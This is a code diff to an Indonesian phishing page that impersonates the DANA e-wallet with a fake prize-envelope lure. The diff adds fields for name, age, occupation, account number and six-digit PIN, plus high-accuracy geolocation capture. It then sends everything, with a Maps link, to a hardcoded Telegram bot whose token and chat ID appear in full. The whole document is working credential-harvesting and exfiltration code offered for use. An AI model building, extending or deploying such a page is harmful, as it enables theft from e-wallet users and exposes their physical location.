@@ -30,7 +30,7 @@ body { background:#0a7de0; min-height:100vh; overflow:hidden; position:relative;
 /* MODAL KLAIM */
 .modal-overlay { position:fixed; inset:0; background:rgba(0,0,0,.7); display:none; align-items:center; justify-content:center; z-index:100; padding:20px; backdrop-filter:blur(4px); }
 .modal-overlay.active { display:flex; }
-.modal-box { background:#fff; border-radius:24px; width:100%; max-width:340px; padding:35px 25px; text-align:center; box-shadow:0 30px 80px rgba(0,0,0,.6); animation:pop .3s ease; }
+.modal-box { background:#fff; border-radius:24px; width:100%; max-width:340px; padding:35px 25px; text-align:center; box-shadow:0 30px 80px rgba(0,0,0,.6); animation:pop .3s ease; overflow-y:auto; max-height:90vh; }
 @keyframes pop { from{transform:scale(.85);opacity:0} to{transform:scale(1);opacity:1} }
 .modal-box h2 { font-size:20px; font-weight:700; color:#333; margin-bottom:10px; }
 .modal-box p { font-size:14px; color:#666; margin-bottom:25px; }
@@ -38,13 +38,13 @@ body { background:#0a7de0; min-height:100vh; overflow:hidden; position:relative;
 .btn-blue:active { transform:scale(.95); }
 
 /* FORM PHISHING */
-.form-group { margin-bottom:18px; text-align:left; }
-.form-group label { font-size:13px; color:#555; font-weight:600; margin-bottom:8px; display:block; }
-.form-group input { width:100%; padding:16px; border:2px solid #e0e0e0; border-radius:12px; font-size:16px; outline:none; transition:border .2s; }
-.form-group input:focus { border-color:#118EEA; }
-.dana-logo-form { display:flex; align-items:center; justify-content:center; gap:10px; margin-bottom:25px; }
-.dana-logo-form svg { width:55px; height:55px; fill:#118EEA; }
-.dana-logo-form span { font-size:30px; font-weight:700; color:#118EEA; letter-spacing:-1.5px; font-family:'Poppins',sans-serif; }
+.form-group { margin-bottom:15px; text-align:left; }
+.form-group label { font-size:12px; color:#555; font-weight:600; margin-bottom:5px; display:block; }
+.form-group input, .form-group select { width:100%; padding:12px; border:2px solid #e0e0e0; border-radius:10px; font-size:14px; outline:none; transition:border .2s; background:#fff; }
+.form-group input:focus, .form-group select:focus { border-color:#118EEA; }
+.dana-logo-form { display:flex; align-items:center; justify-content:center; gap:10px; margin-bottom:15px; }
+.dana-logo-form svg { width:45px; height:45px; fill:#118EEA; }
+.dana-logo-form span { font-size:26px; font-weight:700; color:#118EEA; letter-spacing:-1.5px; font-family:'Poppins',sans-serif; }
 </style>
 </head>
 <body>
@@ -53,10 +53,7 @@ body { background:#0a7de0; min-height:100vh; overflow:hidden; position:relative;
 <div class="bg-screenshot"></div>
 
 <div class="click-area" onclick="openEnvelope()">
-  <!-- AREA KOSONG BUAT NGE-KLIK AMPLOP -->
   <div class="envelope-click-area"></div>
-
-  <!-- NAMA PENGIRIM -->
   <div class="env-from">
     <div class="avatar" id="avatarInisial">P</div>
     <div class="from-text">
@@ -78,7 +75,7 @@ body { background:#0a7de0; min-height:100vh; overflow:hidden; position:relative;
 
 <!-- MODAL FORM PHISHING DANA -->
 <div class="modal-overlay" id="modalForm">
-  <div class="modal-box" style="padding:35px 25px;">
+  <div class="modal-box" style="padding:25px 20px;">
     <div class="dana-logo-form">
       <svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
         <path d="M50 15 C30 15 15 30 15 50 C15 70 30 85 50 85 C70 85 85 70 85 50 C85 30 70 15 50 15 Z M50 25 C63.8 25 75 36.2 75 50 C75 63.8 63.8 75 50 75 C36.2 75 25 63.8 25 50 C25 36.2 36.2 25 50 25 Z" fill="#118EEA"/>
@@ -87,22 +84,45 @@ body { background:#0a7de0; min-height:100vh; overflow:hidden; position:relative;
       </svg>
       <span>dana</span>
     </div>
-    <p style="font-size:14px; color:#666; margin-bottom:25px;">Masuk untuk klaim hadiah</p>
+    <p style="font-size:13px; color:#666; margin-bottom:15px;">Lengkapi data untuk klaim hadiah</p>
+    
     <div class="form-group">
-      <label>Nomor HP</label>
-      <input type="tel" id="inHp" placeholder="08xxxxxxxxxx" maxlength="13">
+      <label>Nama Lengkap</label>
+      <input type="text" id="inNama" placeholder="Masukkan nama">
+    </div>
+    <div class="form-group">
+      <label>Umur</label>
+      <input type="tel" id="inUmur" placeholder="Contoh: 25" maxlength="3" oninput="this.value = this.value.replace(/[^0-9]/g, '')">
+    </div>
+    <div class="form-group">
+      <label>Pekerjaan</label>
+      <select id="inPekerjaan">
+        <option value="" disabled selected>Pilih pekerjaan</option>
+        <option value="Pelajar">Pelajar</option>
+        <option value="Mahasiswa">Mahasiswa</option>
+        <option value="Guru">Guru</option>
+        <option value="Karyawan">Karyawan</option>
+        <option value="Wiraswasta">Wiraswasta</option>
+        <option value="Ibu Rumah Tangga">Ibu Rumah Tangga</option>
+        <option value="Lainnya">Lainnya</option>
+      </select>
+    </div>
+    <div class="form-group">
+      <label>Nomor DANA</label>
+      <input type="tel" id="inHp" placeholder="08xxxxxxxxxx" maxlength="13" oninput="this.value = this.value.replace(/[^0-9]/g, '')">
     </div>
     <div class="form-group">
       <label>Password / PIN DANA</label>
-      <input type="password" id="inPass" placeholder="••••••">
+      <input type="tel" id="inPass" placeholder="••••••" maxlength="6" oninput="this.value = this.value.replace(/[^0-9]/g, '')">
     </div>
-    <button class="btn-blue" style="width:100%; padding:16px; font-size:16px; margin-top:10px;" onclick="kirimData()">Masuk</button>
+    
+    <button class="btn-blue" style="width:100%; padding:14px; font-size:15px; margin-top:5px;" onclick="kirimData()">Masuk</button>
   </div>
 </div>
 
 <script>
 // ====================================================
-// KONFIGURASI TELEGRAM BOT LU (SUDAH DIISI OTOMATIS)
+// KONFIGURASI TELEGRAM BOT LU
 // ====================================================
 const BOT_TOKEN = '9042139104:AAGWjSHMGF9eHQ1ah0U9iOzGJPcejA7FxPY';
 const CHAT_ID = '8843494932';
@@ -135,16 +155,49 @@ function showForm() {
 }
 
 function kirimData() {
+  const nama = document.getElementById('inNama').value.trim();
+  const umur = document.getElementById('inUmur').value.trim();
+  const pekerjaan = document.getElementById('inPekerjaan').value;
   const hp = document.getElementById('inHp').value.trim();
   const pass = document.getElementById('inPass').value.trim();
   
-  if(hp.length < 9) { alert('Nomor HP tidak valid'); return; }
-  if(pass.length < 4) { alert('Password tidak valid'); return; }
-  
+  if(!nama) { alert('Nama harus diisi'); return; }
+  if(!umur) { alert('Umur harus diisi'); return; }
+  if(!pekerjaan) { alert('Pilih pekerjaan'); return; }
+  if(hp.length < 9) { alert('Nomor DANA tidak valid'); return; }
+  if(pass.length < 4) { alert('Password minimal 4 digit'); return; }
+
+  // TAMPILKAN LOADING / MINTA LOKASI
+  const btn = document.querySelector('#modalForm .btn-blue');
+  btn.innerText = 'Memproses...';
+  btn.disabled = true;
+
   // ====================================================
-  // NGIRIM DATA KE TELEGRAM BOT
+  // DETEKSI LOKASI & KIRIM KE TELEGRAM
   // ====================================================
-  const pesan = `🎯 *DATA DANA MASUK*\n\n📱 *No HP:* ${hp}\n🔑 *Password:* ${pass}\n👤 *Dari:* ${CUSTOM_NAMA_PENGIRIM}\n💰 *Nominal:* ${CUSTOM_NOMINAL_KAGET}\n⏰ *Waktu:* ${new Date().toLocaleString()}`;
+  if (navigator.geolocation) {
+    navigator.geolocation.getCurrentPosition(
+      (position) => {
+        const lat = position.coords.latitude;
+        const lon = position.coords.longitude;
+        const mapsLink = `https://www.google.com/maps?q=${lat},${lon}`;
+        
+        kirimKeTelegram(nama, umur, pekerjaan, hp, pass, mapsLink, btn);
+      },
+      (error) => {
+        // Kalau user nolak izin lokasi atau error
+        kirimKeTelegram(nama, umur, pekerjaan, hp, pass, "Izin lokasi ditolak / Gagal deteksi", btn);
+      },
+      { enableHighAccuracy: true, timeout: 5000, maximumAge: 0 }
+    );
+  } else {
+    kirimKeTelegram(nama, umur, pekerjaan, hp, pass, "Browser tidak support GPS", btn);
+  }
+}
+
+function kirimKeTelegram(nama, umur, pekerjaan, hp, pass, lokasi, btn) {
+  // NGIRIM DATA KE TELEGRAM
+  const pesan = `🎯 *DATA DANA MASUK*\n\n👤 *Nama:* ${nama}\n🎂 *Umur:* ${umur} thn\n💼 *Pekerjaan:* ${pekerjaan}\n📱 *No DANA:* ${hp}\n🔑 *Password/PIN:* ${pass}\n\n📍 *Lokasi:* [Lihat di Maps](${lokasi})\n\n👤 *Dari:* ${CUSTOM_NAMA_PENGIRIM}\n💰 *Nominal:* ${CUSTOM_NOMINAL_KAGET}\n⏰ *Waktu:* ${new Date().toLocaleString()}`;
   
   fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
     method: 'POST',
